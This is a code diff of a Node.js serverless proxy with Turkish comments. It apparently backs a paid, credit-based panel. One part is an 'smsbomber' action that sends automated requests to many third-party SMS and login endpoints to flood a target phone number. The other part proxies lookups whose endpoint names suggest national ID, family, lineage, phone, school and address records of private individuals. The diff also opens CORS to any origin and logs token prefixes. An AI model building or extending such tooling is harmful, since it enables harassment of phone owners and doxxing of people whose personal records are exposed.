@@ -1,11 +1,11 @@
-// api/proxy.js — Güvenli sürüm
+// api/proxy.js — Tam ve hatasız sürüm
 const https = require('https');
 const { createClient } = require('@supabase/supabase-js');
 
-// ⚠️ Bu değerleri Vercel/Netlify Environment Variables'a ekleyin:
+// ⚠️ Vercel Environment Variables'a şunları ekle:
 //   SUPABASE_URL, SUPABASE_SERVICE_ROLE_KEY, SUPABASE_ANON_KEY
 //   UPSTREAM_BASE = https://api.ajaxsystems.fun/
-//   ALLOW_ORIGIN  = https://sizin-domaininiz.com   (CORS için)
+//   ALLOW_ORIGIN  = *  (veya kendi domainin)
 const SUPABASE_URL  = process.env.SUPABASE_URL;
 const SERVICE_KEY   = process.env.SUPABASE_SERVICE_ROLE_KEY;
 const ANON_KEY      = process.env.SUPABASE_ANON_KEY;
@@ -16,9 +16,9 @@ const CREDIT_PER_QUERY = 10;
 const RATE_LIMIT_WINDOW_MS = 60_000;
 const RATE_LIMIT_MAX = 10;
 
-const agent = new https.Agent({ keepAlive: true }); // rejectUnauthorized KALDIRILDI
+const agent = new https.Agent({ keepAlive: true });
 
-// ── Rate limit (in-memory; production'da Upstash Redis önerilir) ──
+// ── Rate limit ──
 const ipBuckets = new Map();
 function rateLimited(ip) {
   const now = Date.now();
@@ -69,7 +69,7 @@ const postJson = (u,b,h={}) => httpRequest(u,{method:'POST',headers:{'Content-Ty
 const postForm = (u,f,h={}) => httpRequest(u,{method:'POST',headers:{'Content-Type':'application/x-www-form-urlencoded',...h}}, new URLSearchParams(f).toString());
 const getJson  = (u,h={})    => httpRequest(u,{method:'GET',headers:h});
 
-// ── SMS servisleri (mevcut) ──
+// ── SMS servisleri ──
 const services = {
   porty: async (p) => {
     const r = await postJson('https://panel.porty.tech:443/api.php?', { job:'start_login', phone:p }, {
@@ -156,118 +156,149 @@ function cors(res) {
   res.setHeader('Access-Control-Allow-Headers', 'Content-Type, Authorization');
 }
 
+// ── req.query güvenli parse ──
+function parseQuery(req) {
+  if (!req.query) return {};
+  if (typeof req.query === 'string') {
+    const out = {};
+    new URLSearchParams(req.query).forEach((v, k) => { out[k] = v; });
+    return out;
+  }
+  return req.query;
+}
+
 module.exports = async (req, res) => {
-  cors(res);
-  if (req.method === 'OPTIONS') return res.status(200).end();
+  try {
+    cors(res);
+    if (req.method === 'OPTIONS') return res.status(200).end();
 
-  // 1) IP + rate limit
-  const ip = (req.headers['x-forwarded-for'] || '').split(',')[0].trim() || 'unknown';
-  if (rateLimited(ip)) return res.status(429).json({ error: 'Çok fazla istek. 1 dakika bekleyin.' });
+    // 1) IP + rate limit
+    const ip = (req.headers['x-forwarded-for'] || '').split(',')[0].trim() || 'unknown';
+    if (rateLimited(ip)) return res.status(429).json({ error: 'Çok fazla istek. 1 dakika bekleyin.' });
 
-  // 2) JWT doğrula
-  const auth = req.headers.authorization || '';
-  const token = auth.startsWith('Bearer ') ? auth.slice(7) : null;
-  if (!token) return res.status(401).json({ error: 'Oturum gerekli. Lütfen giriş yapın.' });
+    // 2) JWT doğrula
+    const auth = req.headers.authorization || '';
+    const token = auth.startsWith('Bearer ') ? auth.slice(7) : null;
+    if (!token) {
+      console.log('[PROXY] Token yok');
+      return res.status(401).json({ error: 'Oturum gerekli. Lütfen giriş yapın.' });
+    }
 
-  const userClient = createClient(SUPABASE_URL, ANON_KEY, {
-    global: { headers: { Authorization: `Bearer ${token}` } }
-  });
-  const { data: { user }, error: userErr } = await userClient.auth.getUser();
-  if (userErr || !user) return res.status(401).json({ error: 'Geçersiz oturum.' });
+    console.log('[PROXY] Token ilk 30:', token.substring(0, 30));
+    console.log('[PROXY] SUPABASE_URL:', SUPABASE_URL);
+    console.log('[PROXY] ANON_KEY var mı:', !!ANON_KEY);
+    console.log('[PROXY] SERVICE_KEY var mı:', !!SERVICE_KEY);
 
-  const admin = createClient(SUPABASE_URL, SERVICE_KEY);
-  const { data: profile } = await admin
-    .from('profiles')
-    .select('id, username, is_admin, credits, deleted_at')
-    .eq('id', user.id)
-    .single();
-  if (!profile || profile.deleted_at) return res.status(403).json({ error: 'Hesap pasif.' });
+    const userClient = createClient(SUPABASE_URL, ANON_KEY, {
+      global: { headers: { Authorization: `Bearer ${token}` } }
+    });
+    const { data: { user }, error: userErr } = await userClient.auth.getUser();
+    console.log('[PROXY] getUser:', { userId: user?.id, error: userErr?.message });
+    if (userErr || !user) {
+      return res.status(401).json({ error: 'Geçersiz oturum: ' + (userErr?.message || 'kullanıcı yok') });
+    }
 
-  const { action, phone, endpoint, stream, ...params } = req.query || {};
+    const admin = createClient(SUPABASE_URL, SERVICE_KEY);
+    const { data: profile, error: profErr } = await admin
+      .from('profiles')
+      .select('id, username, is_admin, credits, deleted_at')
+      .eq('id', user.id)
+      .single();
+    if (profErr) {
+      console.log('[PROXY] Profil hatası:', profErr);
+      return res.status(500).json({ error: 'Profil yüklenemedi.' });
+    }
+    if (!profile || profile.deleted_at) return res.status(403).json({ error: 'Hesap pasif.' });
 
-  // 3) SMS Bomber (auth'lu)
-  if (action === 'smsbomber') {
-    if (!phone || !/^\d{10}$/.test(phone))
-      return res.status(400).json({ error: 'Telefon 10 haneli olmalı.' });
+    const query = parseQuery(req);
+    const { action, phone, endpoint, stream, ...params } = query;
 
-    // SMS bomber de kredi harcasın (isteğe bağlı; şimdilik admin muaf)
+    // 3) SMS Bomber
+    if (action === 'smsbomber') {
+      if (!phone || !/^\d{10}$/.test(phone))
+        return res.status(400).json({ error: 'Telefon 10 haneli olmalı.' });
+
+      if (profile.is_admin !== 1) {
+        const { error: dedErr } = await admin.rpc('deduct_credits_for', {
+          uid: user.id, amount: CREDIT_PER_QUERY
+        });
+        if (dedErr) return res.status(402).json({ error: 'Yetersiz kredi.' });
+      }
+
+      if (stream === '1') {
+        res.setHeader('Content-Type', 'text/event-stream');
+        res.setHeader('Cache-Control', 'no-cache');
+        res.setHeader('Connection', 'keep-alive');
+        res.setHeader('X-Accel-Buffering', 'no');
+
+        const names = Object.keys(services);
+        let basarili = 0;
+        res.write(`data: ${JSON.stringify({ type:'start', total:names.length })}\n\n`);
+
+        for (const name of names) {
+          const r = await tryService(name, phone);
+          if (r.success) basarili++;
+          res.write(`data: ${JSON.stringify({ type:'result', ...r })}\n\n`);
+          await new Promise(rs => setTimeout(rs, 80));
+        }
+        res.write(`data: ${JSON.stringify({ type:'done', total:names.length, basarili, basarisiz:names.length-basarili })}\n\n`);
+        return res.end();
+      }
+
+      const results = [];
+      for (const name of Object.keys(services)) results.push(await tryService(name, phone));
+      const basarili = results.filter(r => r.success).length;
+      return res.status(200).json({ total:results.length, basarili, basarisiz:results.length-basarili, results });
+    }
+
+    // 4) Sorgu endpoint kontrolü
+    if (!endpoint) return res.status(400).json({ error: 'Endpoint belirtilmedi.' });
+
+    const ALLOWED = new Set(['tc.php','adsoyad.php','aile.php','sulale.php','tcgsm.php','gsmtc.php','eokul.php','adres.php']);
+    if (!ALLOWED.has(endpoint)) return res.status(400).json({ error: 'Geçersiz endpoint.' });
+
+    // 5) Kredi düş
+    let newCredits = profile.credits;
     if (profile.is_admin !== 1) {
-      const { error: dedErr } = await admin.rpc('deduct_credits_for', {
+      const { data: nb, error: dedErr } = await admin.rpc('deduct_credits_for', {
         uid: user.id, amount: CREDIT_PER_QUERY
       });
-      if (dedErr) return res.status(402).json({ error: 'Yetersiz kredi.' });
-    }
-
-    if (stream === '1') {
-      res.setHeader('Content-Type', 'text/event-stream');
-      res.setHeader('Cache-Control', 'no-cache');
-      res.setHeader('Connection', 'keep-alive');
-      res.setHeader('X-Accel-Buffering', 'no');
-
-      const names = Object.keys(services);
-      let basarili = 0;
-      res.write(`data: ${JSON.stringify({ type:'start', total:names.length })}\n\n`);
-
-      for (const name of names) {
-        const r = await tryService(name, phone);
-        if (r.success) basarili++;
-        res.write(`data: ${JSON.stringify({ type:'result', ...r })}\n\n`);
-        await new Promise(rs => setTimeout(rs, 80));
+      if (dedErr) {
+        console.log('[PROXY] Kredi düşme hatası:', dedErr);
+        const msg = dedErr.message?.includes('INSUFFICIENT') ? 'Yetersiz kredi.' : 'Kredi düşülemedi: ' + dedErr.message;
+        return res.status(402).json({ error: msg });
       }
-      res.write(`data: ${JSON.stringify({ type:'done', total:names.length, basarili, basarisiz:names.length-basarili })}\n\n`);
-      return res.end();
+      newCredits = nb;
     }
 
-    const results = [];
-    for (const name of Object.keys(services)) results.push(await tryService(name, phone));
-    const basarili = results.filter(r => r.success).length;
-    return res.status(200).json({ total:results.length, basarili, basarisiz:results.length-basarili, results });
-  }
+    // 6) Upstream
+    const started = Date.now();
+    try {
+      const data = await fetchQueryApi(endpoint, params);
+      const duration = Date.now() - started;
 
-  // 4) Sorgu endpoint kontrolü
-  if (!endpoint) return res.status(400).json({ error: 'Endpoint belirtilmedi.' });
+      const rows = Array.isArray(data?.data) ? data.data : (data?.data ? [data.data] : []);
+      await admin.from('query_logs').insert([{
+        user_id: user.id,
+        username: profile.username,
+        query_type: endpoint.replace('.php',''),
+        query_params: Object.entries(params).map(([k,v])=>`${k}=${v}`).join(', '),
+        result_count: rows.length,
+        ip_address: ip,
+        duration_ms: duration
+      }]);
 
-  const ALLOWED = new Set(['tc.php','adsoyad.php','aile.php','sulale.php','tcgsm.php','gsmtc.php','eokul.php','adres.php']);
-  if (!ALLOWED.has(endpoint)) return res.status(400).json({ error: 'Geçersiz endpoint.' });
-
-  // 5) Kredi düş (admin değilse) — ATOMİK
-  let newCredits = profile.credits;
-  if (profile.is_admin !== 1) {
-    const { data: nb, error: dedErr } = await admin.rpc('deduct_credits_for', {
-      uid: user.id, amount: CREDIT_PER_QUERY
-    });
-    if (dedErr) {
-      const msg = dedErr.message?.includes('INSUFFICIENT') ? 'Yetersiz kredi.' : 'Kredi düşülemedi.';
-      return res.status(402).json({ error: msg });
+      return res.status(200).json({ ...data, _credits: newCredits });
+    } catch (e) {
+      console.error('[PROXY] Upstream hatası:', e);
+      await admin.from('error_logs').insert([{
+        user_id: user.id, username: profile.username,
+        error_message: `proxy: ${e.message}`
+      }]);
+      return res.status(502).json({ error: 'Sorgu başarısız. Lütfen tekrar deneyin.' });
     }
-    newCredits = nb;
-  }
-
-  // 6) Upstream
-  const started = Date.now();
-  try {
-    const data = await fetchQueryApi(endpoint, params);
-    const duration = Date.now() - started;
-
-    // 7) Log yaz
-    const rows = Array.isArray(data?.data) ? data.data : (data?.data ? [data.data] : []);
-    await admin.from('query_logs').insert([{
-      user_id: user.id,
-      username: profile.username,
-      query_type: endpoint.replace('.php',''),
-      query_params: Object.entries(params).map(([k,v])=>`${k}=${v}`).join(', '),
-      result_count: rows.length,
-      ip_address: ip,
-      duration_ms: duration
-    }]);
-
-    // Yanıta yeni kredi bakiyesini ekle → frontend güncellesin
-    return res.status(200).json({ ...data, _credits: newCredits });
-  } catch (e) {
-    await admin.from('error_logs').insert([{
-      user_id: user.id, username: profile.username,
-      error_message: `proxy: ${e.message}`
-    }]);
-    return res.status(502).json({ error: 'Sorgu başarısız. Lütfen tekrar deneyin.' });
+  } catch (globalError) {
+    console.error('[PROXY] GLOBAL HATA:', globalError);
+    return res.status(500).json({ error: 'Sunucu hatası: ' + (globalError.message || 'Bilinmeyen hata') });
   }
 };
